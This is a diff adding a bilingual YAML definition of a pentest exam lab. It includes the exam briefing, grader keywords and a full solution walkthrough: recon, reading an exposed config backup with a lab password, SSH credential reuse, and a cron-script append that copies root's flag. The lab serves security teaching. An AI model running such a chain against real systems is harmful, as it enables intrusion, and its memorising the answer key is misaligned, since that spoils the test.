@@ -1,0 +1,154 @@
+id: f05-esame
+path: fondamenti
+area: network
+level: facile
+score: 5
+order: 9
+exam: true
+time_limit_min: 120
+reset_penalty: 10
+tags: [esame, report]
+guides: [metodo, privesc-linux, report]
+cwes: [548, 538, 798, 732, 1391]
+title: {it: "Esame Fondamenti · Officina Rossi", en: "Foundations exam · Officina Rossi"}
+summary:
+  it: "Primo pentest completo e senza aiuti: due server, una catena dall'esterno fino a root, con report finale."
+  en: "First full pentest with no help: two servers, a chain from the outside to root, with a final report."
+briefing:
+  it: |
+    **Incarico.** *Officina Rossi srl*, un'officina meccanica con 12 dipendenti, ti incarica di un
+    penetration test della sua piccola rete: **10.66.15.0/24**. Obiettivo: capire fin dove arriverebbe
+    un attaccante esterno. Tutto il resto è fuori scope.
+
+    **Regole d'esame**
+    - **120 minuti** di tempo effettivo: l'orologio si ferma quando metti il lab in pausa.
+    - Nessun suggerimento. Ogni reset costa **10 punti**.
+    - Alla fine scrivi il **report** qui sotto: per ogni problema indica cosa hai trovato, dove,
+      perché è grave e come si risolve. Il controllo automatico verifica che hai documentato
+      tutte le vulnerabilità della catena.
+  en: |
+    **Engagement.** *Officina Rossi srl*, a 12-person car repair shop, hires you for a penetration
+    test of its small network: **10.66.15.0/24**. Goal: find out how far an external attacker
+    would get. Everything else is out of scope.
+
+    **Exam rules**
+    - **120 minutes** of active time: the clock stops while the lab is paused.
+    - No hints. Each reset costs **10 points**.
+    - At the end write the **report** below: for each issue state what you found, where,
+      why it matters and how to fix it. The automatic check verifies that you documented
+      every vulnerability in the chain.
+networks:
+  - {name: lan, subnet: 10.66.15.0/24, attacker: true}
+hosts:
+  - {name: www, build: www, hostname: www-rossi, ips: {lan: 10.66.15.10}, mem_mb: 40, cpus: 0.5}
+  - {name: gest, build: gest, hostname: gestionale, ips: {lan: 10.66.15.20}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso al gestionale", en: "Access to the management server"}, points: 40, host: gest, path: /home/officina/user.txt, owner: "officina:officina", mode: "0600"}
+  - {id: root, title: {it: "Root sul gestionale", en: "Root on the management server"}, points: 60, host: gest, path: /root/root.txt, owner: "root:root", mode: "0600"}
+findings:
+  - id: listing
+    points: 20
+    title: {it: "Directory listing con backup di configurazione esposto", en: "Directory listing exposing a configuration backup"}
+    keywords: ["listing|elenco|indice|index of|directory", "config.php.bak|backup|.bak"]
+  - id: reuse
+    points: 20
+    title: {it: "Credenziali riutilizzate tra database e SSH", en: "Credentials reused between database and SSH"}
+    keywords: ["riutil|riuso|stessa password|same password|reuse|reused", "ssh"]
+  - id: cron
+    points: 20
+    title: {it: "Script eseguito da root via cron e modificabile dal gruppo officina", en: "Root cron script writable by the officina group"}
+    keywords: ["cron", "backup.sh", "scrivibil|modificabil|writable|permess|permission"]
+
+solution:
+  it: |
+    ## 1. Ricognizione
+    ```
+    nmap -sV 10.66.15.0/24
+    ```
+    Due host: **10.66.15.10** (web, Python http.server) e **10.66.15.20** (`gestionale`, solo SSH).
+
+    ## 2. Il sito: directory listing
+    La home dice "in costruzione". Cerca cartelle:
+    ```
+    gobuster dir -u http://10.66.15.10/ -w /usr/share/wordlists/dirb/common.txt
+    curl http://10.66.15.10/old/
+    ```
+    `/old/` non ha una pagina index, quindi il server **elenca i file** (directory listing). Tra questi c'è un backup:
+    ```
+    curl http://10.66.15.10/old/config.php.bak
+    ```
+    Il `.bak` non viene eseguito come PHP ma servito come testo: dentro ci sono le credenziali del database, utente `officina`, password `Rossi_2019!`, host `10.66.15.20`.
+
+    ## 3. Riuso delle credenziali
+    Sul gestionale c'è solo SSH. Prova la stessa password:
+    ```
+    ssh officina@10.66.15.20
+    cat ~/user.txt
+    ```
+    Funziona: la password del database è anche quella dell'account di sistema.
+
+    ## 4. Privilege escalation via cron
+    ```
+    id
+    cat /etc/cron.d/*
+    ls -la /opt/backup/backup.sh
+    ```
+    Root esegue `/opt/backup/backup.sh` **ogni minuto**, e il file è `root:officina` con permessi `0775`: il tuo gruppo può modificarlo. Aggiungi un comando: lo eseguirà root.
+    ```
+    echo 'cp /root/root.txt /tmp/r.txt; chmod 644 /tmp/r.txt' >> /opt/backup/backup.sh
+    ```
+    Aspetta al massimo un minuto, poi `cat /tmp/r.txt`.
+
+    ## 5. Il report
+    Il controllo automatico cerca tre problemi. Per ognuno scrivi cosa, dove, perché è grave e come si risolve:
+    - **Directory listing** su `http://10.66.15.10/old/` con il **backup** `config.php.bak` leggibile. *Fix:* disattivare il listing e togliere i backup dalla cartella web.
+    - **Password riutilizzata**: la stessa password del database apre l'**SSH** di `officina`. *Fix:* password diverse per ogni servizio, accesso SSH solo con chiavi.
+    - **Script cron di root modificabile**: `backup.sh` è eseguito da root ma **scrivibile** dal gruppo officina. *Fix:* `chown root:root` e `chmod 755` sullo script e sulla sua cartella.
+
+    *Lezione:* nessuno dei tre problemi da solo dà root. È la **catena** a farlo, ed è la catena che il report deve raccontare.
+  en: |
+    ## 1. Recon
+    ```
+    nmap -sV 10.66.15.0/24
+    ```
+    Two hosts: **10.66.15.10** (web, Python http.server) and **10.66.15.20** (`gestionale`, SSH only).
+
+    ## 2. The website: directory listing
+    The home page says "under construction". Look for folders:
+    ```
+    gobuster dir -u http://10.66.15.10/ -w /usr/share/wordlists/dirb/common.txt
+    curl http://10.66.15.10/old/
+    ```
+    `/old/` has no index page, so the server **lists its files** (directory listing). One of them is a backup:
+    ```
+    curl http://10.66.15.10/old/config.php.bak
+    ```
+    A `.bak` is not executed as PHP but served as text: it contains the database credentials, user `officina`, password `Rossi_2019!`, host `10.66.15.20`.
+
+    ## 3. Credential reuse
+    The management server only has SSH. Try the same password:
+    ```
+    ssh officina@10.66.15.20
+    cat ~/user.txt
+    ```
+    It works: the database password is also the system account password.
+
+    ## 4. Privilege escalation via cron
+    ```
+    id
+    cat /etc/cron.d/*
+    ls -la /opt/backup/backup.sh
+    ```
+    Root runs `/opt/backup/backup.sh` **every minute**, and the file is `root:officina` with mode `0775`: your group can modify it. Append a command: root will run it.
+    ```
+    echo 'cp /root/root.txt /tmp/r.txt; chmod 644 /tmp/r.txt' >> /opt/backup/backup.sh
+    ```
+    Wait up to a minute, then `cat /tmp/r.txt`.
+
+    ## 5. The report
+    The automatic check looks for three issues. For each, state what, where, why it matters and how to fix it:
+    - **Directory listing** at `http://10.66.15.10/old/` exposing the **backup** `config.php.bak`. *Fix:* disable listing and remove backups from the web root.
+    - **Reused password**: the database password also opens **SSH** for `officina`. *Fix:* a distinct password per service, SSH with keys only.
+    - **Writable root cron script**: `backup.sh` runs as root but is **writable** by the officina group. *Fix:* `chown root:root` and `chmod 755` on the script and its folder.
+
+    *Lesson:* none of the three issues gives root on its own. The **chain** does, and the chain is what the report must tell.
